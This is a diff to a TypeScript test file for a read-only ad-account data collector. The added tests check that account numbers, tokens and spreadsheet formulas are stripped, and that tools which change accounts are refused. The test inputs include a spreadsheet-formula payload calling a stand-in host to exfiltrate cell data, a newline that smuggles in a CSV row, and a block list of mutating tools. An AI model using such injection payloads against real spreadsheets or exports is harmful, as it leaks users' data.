@@ -4,7 +4,7 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { queries, toGaql, assertReadOnly, get, rowsOf, mapAccount } from '../src/collect/gaql';
 import { connect } from '../src/collect/mcp';
-import { LiveCollector, CollectorConfig, aliasOf, aliasSalt, probeTools, shapeOf } from '../src/collect/live';
+import { LiveCollector, CollectorConfig, aliasOf, aliasSalt, probeTools, shapeOf, sanitize, csvCell } from '../src/collect/live';
 import { runEngine } from '../src/engine/run';
 import { defaultParams } from '../src/engine/params';
 import { provisionalGoal } from '../src/engine/plan';
@@ -38,6 +38,28 @@ describe('questions the desk may ask', () => {
     expect(m.daily).toEqual([{ date: '2026-09-30', clientId: 'acc-abc', campaignId: m.campaigns[0]!.id, impressions: 10, clicks: 3, cost: 1.5, conversions: 0.5, convValue: 20, lostIsBudget: null }]);
     expect(m.searchTerms).toHaveLength(1); expect(m.searchTerms[0]).toMatchObject({ term: 'red shoes', clicks: 5, cost: 1.5 });
     expect(m.notes.join(' ')).toMatch(/1 campaigns/);
+  });
+});
+
+describe('what the owner may share and what is written locally', () => {
+  it('shapes, tool descriptions and the accounts list never carry account numbers, tokens or formulas', () => {
+    const out = JSON.stringify(shapeOf({ structuredContent: { 'customers/1234567890': [{ 'token ya29.a0AfH6SMBxsecret': 1 }], 'AW-987654321': 'x', campaign: { name: 'Secret' } } }));
+    expect(out).not.toMatch(/1234567890|ya29|987654321|Secret/); expect(out).toMatch(/campaign/);
+    expect(JSON.stringify(sanitize({ properties: { customer_id: { description: 'e.g. 123-456-7890 or AW-123456789' } } }))).not.toMatch(/123|AW-/);
+    expect(csvCell('=HYPERLINK("http://x.example/?d="&B3) 123-456-7890')).not.toMatch(/^"=|123-456|http/);
+    expect(csvCell('ACME\nacc-aaaaaaaaaa,ACME (moved here),read')).not.toMatch(/\n/);
+  });
+  it('a configuration that names a tool which changes accounts, or smuggles extra arguments, is refused', () => {
+    for (const tool of ['update_campaign_budget', 'mutate', 'create_campaign', 'pause_ads', 'set_budget', 'add_negative'])
+      expect(() => CollectorConfig.parse({ ads: { command: 'node', tool, mode: 'gaql', customers: ['111-111-1111'] } }), tool).toThrow();
+    for (const k of ['operations', 'validate_only', 'partial_failure', 'query'])
+      expect(() => CollectorConfig.parse({ ads: { command: 'node', tool: 'search', mode: 'gaql', customers: ['111-111-1111'], extraArgs: { [k]: true } } }), k).toThrow();
+    expect(() => assertReadOnly("SELECT campaign.id FROM campaign WHERE campaign.name = 'x'\nUNION")).toThrow();
+  });
+  it('one account with an odd row fails alone; the others are still read', async () => {
+    const m = mapAccount('acc-abc', 'Shop', 'leadgen', ASOF, { campaigns: [{ 'campaign.id': '11', 'campaign.name': 'x'.repeat(400), 'campaign.status': 'ENABLED', 'campaign.advertising_channel_type': 'SEARCH', 'campaign_budget.amount_micros': '1000000' }, { 'campaign.id': '11', 'campaign.status': 'ENABLED', 'campaign.advertising_channel_type': 'SEARCH' }],
+      daily: [{ 'campaign.id': '11', 'segments.date': '2026-09-30', 'metrics.cost_micros': '-5000000', 'metrics.conversions': -2 }, { 'campaign.id': '11', 'segments.date': '', 'metrics.clicks': '3' }], terms: [], conversionActions: [], ads: [], changes: [] });
+    expect(m.campaigns).toHaveLength(1); expect(m.daily).toHaveLength(1); expect(m.daily[0]).toMatchObject({ cost: 0, conversions: 0 });
   });
 });
 
